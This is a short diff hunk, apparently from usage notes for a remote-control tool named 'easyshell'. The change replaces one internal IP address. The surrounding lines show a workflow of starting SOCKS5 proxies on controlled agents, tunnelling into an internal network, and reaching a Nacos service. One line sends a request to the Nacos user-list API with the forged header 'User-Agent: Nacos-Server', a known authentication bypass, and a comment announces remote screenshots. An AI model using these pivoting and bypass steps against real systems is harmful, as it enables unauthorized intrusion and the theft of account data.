@@ -307,7 +307,7 @@ easyshell_start_socks5(uid_a, port=1080, group_key="scan")
 easyshell_start_socks5(uid_b, port=1080, group_key="scan")
 easyshell_tunnel_test(uid, 1080)          # 快速探测
 easyshell_tunnel_probe(uid, 1080, target="8.8.8.8:53")  # SOCKS5 端到端
-easyshell_tunnel_curl(1080, "http://192.168.1.10:8848/nacos/")
+easyshell_tunnel_curl(1080, "http://10.0.0.10:8848/nacos/")
 easyshell_send_http("http://直连目标:8848/nacos/v1/auth/users?pageNo=1&pageSize=10", headers="User-Agent: Nacos-Server")
 
 # 6. 远程截屏 → 对话展示
